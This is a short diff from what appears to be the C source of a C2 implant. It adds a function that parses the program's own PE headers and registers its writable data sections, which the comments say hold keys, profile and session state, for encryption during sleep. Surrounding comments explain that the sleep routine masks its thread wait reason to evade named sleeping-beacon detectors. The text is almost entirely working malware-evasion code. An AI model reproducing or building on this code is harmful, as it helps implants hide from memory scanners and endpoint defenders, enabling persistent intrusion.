@@ -77,6 +77,35 @@ static void SleepDecrypt()
      NtWaitForSingleObject(self) -> UserRequest（与普通程序等待事件一致）
    社区里 Hunt-Sleeping-Beacons / BeaconHunter 一类检测就是盯 WaitReason 的。
    编译加 -DNO_WAITREASON_MASK 可退回 NtDelayExecution。 */
+/* 只登记可写数据段：.text 里正在跑睡眠循环，加密它会立刻崩；.rdata 只读、写不进去。
+   于是 .data / .bss（含密钥、profile、会话状态）是安全且有效的目标。 */
+void SleepObfEnableForOwnImage(void)
+{
+#ifdef NO_SLEEP_MASK
+	return;
+#else
+	HMODULE hSelf = ApiWin->GetModuleHandleA(NULL);
+	if (!hSelf)
+		return;
+
+	PBYTE base = (PBYTE)hSelf;
+	PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)base;
+	if (dos->e_magic != IMAGE_DOS_SIGNATURE)
+		return;
+	PIMAGE_NT_HEADERS nt = (PIMAGE_NT_HEADERS)(base + dos->e_lfanew);
+	if (nt->Signature != IMAGE_NT_SIGNATURE)
+		return;
+
+	PIMAGE_SECTION_HEADER sec = IMAGE_FIRST_SECTION(nt);
+	for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+		BOOL writable = (sec[i].Characteristics & IMAGE_SCN_MEM_WRITE) != 0;
+		BOOL execute  = (sec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE) != 0;
+		if (writable && !execute && sec[i].Misc.VirtualSize >= (GCM_NONCE_SIZE + GCM_TAG_SIZE + 16))
+			SleepObfTrackRegion(base + sec[i].VirtualAddress, sec[i].Misc.VirtualSize);
+	}
+#endif
+}
+
 void mySleep(ULONG ms)
 {
 	if (ms == 0) return;
